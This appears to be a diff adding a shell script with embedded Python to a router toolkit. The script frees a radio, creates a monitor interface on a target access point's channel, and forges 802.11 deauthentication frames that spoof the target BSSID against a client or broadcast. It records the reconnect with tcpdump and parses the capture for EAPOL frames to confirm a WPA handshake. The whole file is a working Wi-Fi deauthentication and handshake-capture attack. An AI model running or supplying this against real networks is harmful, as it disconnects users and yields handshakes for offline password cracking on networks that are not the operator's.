@@ -1,0 +1,100 @@
+#!/bin/sh
+# Channel-aware handshake capture: take the radio's AP down, put a monitor
+# interface on the target AP's channel, deauth, capture the reconnect.
+# Usage: ddk-handshake-capture PHY CHANNEL BSSID CLIENT|@EMPTY@ SECONDS OUTPUT_PCAP
+set -u
+phy="$1"
+channel="$2"
+bssid="$3"
+client="$4"
+seconds="${5:-20}"
+out="$6"
+[ "$client" = "@EMPTY@" ] && client=""
+dir="$(dirname "$out")"
+mkdir -p "$dir"
+
+radio=""
+real="$(readlink -f "/sys/class/ieee80211/$phy/device" 2>/dev/null || true)"
+for r in radio0 radio1 radio2; do
+	p="$(uci -q get "wireless.$r.path" 2>/dev/null || true)"
+	[ -n "$p" ] || continue
+	case "$real" in */"$p") radio="$r"; break ;; esac
+done
+
+mon="ddkhs$$"
+tp=""
+cleanup() {
+	[ -n "$tp" ] && kill "$tp" 2>/dev/null
+	iw dev "$mon" del 2>/dev/null
+	[ -n "$radio" ] && ubus call network.wireless up '{"device":"'"$radio"'"}' >/dev/null 2>&1
+	exit 0
+}
+trap cleanup TERM INT EXIT
+
+if [ -n "$radio" ]; then
+	echo "Stopping $radio (AP) to free the radio for channel $channel"
+	ubus call network.wireless down '{"device":"'"$radio"'"}' >/dev/null 2>&1
+	sleep 3
+fi
+iw phy "$phy" interface add "$mon" type monitor 2>/dev/null || { echo "Cannot create a monitor interface on $phy"; exit 1; }
+ip link set "$mon" up
+sleep 1
+iw dev "$mon" set channel "$channel" 2>/dev/null
+cur="$(iw dev "$mon" info 2>/dev/null | sed -n 's/.*channel \([0-9]*\).*/\1/p')"
+echo "Monitor $mon on channel ${cur:-?} (target $channel), AP $bssid"
+if [ -n "$channel" ] && [ "$cur" != "$channel" ]; then
+	echo "Could not set channel $channel (still on ${cur:-?})"
+fi
+
+tcpdump -i "$mon" -s 0 -U -w "$out" 2>/dev/null &
+tp=$!
+sleep 1
+python3 - "$mon" "$bssid" "$client" <<'PY'
+import socket, struct, sys, time
+iface, bssid, client = sys.argv[1], sys.argv[2], sys.argv[3]
+def mac(s):
+    return bytes(int(x, 16) for x in s.split(':'))
+ap = mac(bssid)
+dst = mac(client) if client else b'\xff' * 6
+frame = struct.pack('<HH', 0x00c0, 0) + dst + ap + ap + struct.pack('<H', 0)
+s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW)
+s.bind((iface, 0))
+sent = 0
+for _ in range(40):
+    try:
+        s.send(frame); sent += 1
+    except OSError:
+        pass
+    time.sleep(0.05)
+print("Sent %d deauth frames to %s from %s" % (sent, client or "broadcast", bssid))
+PY
+echo "Waiting $seconds s for the client to reconnect…"
+sleep "$seconds"
+kill "$tp" 2>/dev/null
+wait "$tp" 2>/dev/null
+tp=""
+size="$(wc -c < "$out" 2>/dev/null || echo 0)"
+echo "Capture saved: $out ($size bytes)"
+python3 - "$out" <<'PY' 2>/dev/null || true
+import struct, sys
+d = open(sys.argv[1], 'rb').read()
+be = d[:4] in (b'\xa1\xb2\xc3\xd4', b'\xa1\xb2\x3c\x4d')
+e = '>' if be else '<'
+off = 24; n = 0; eapol = 0; deauth = 0
+while off + 16 <= len(d):
+    _, _, incl, _ = struct.unpack(e + 'IIII', d[off:off+16]); off += 16
+    pkt = d[off:off+incl]; off += incl; n += 1
+    if len(pkt) < 40: continue
+    rl = struct.unpack('<H', pkt[2:4])[0]
+    f = pkt[rl:]
+    if len(f) < 24: continue
+    fc = struct.unpack('<H', f[0:2])[0]
+    t = (fc >> 2) & 3; st = (fc >> 4) & 0xf
+    if t == 0 and st == 12: deauth += 1
+    if t == 2:
+        hdr = 24 + (2 if st & 8 else 0)
+        if len(f) >= hdr + 8 and f[hdr:hdr+2] == b'\xaa\xaa' and f[hdr+2:hdr+4] == b'\x03\x00' and f[hdr+6:hdr+8] == b'\x88\x8e':
+            eapol += 1
+print("Frames: %d  Deauth: %d  EAPOL: %d" % (n, deauth, eapol))
+print("HANDSHAKE CAPTURED" if eapol else "No EAPOL frames in this capture")
+PY
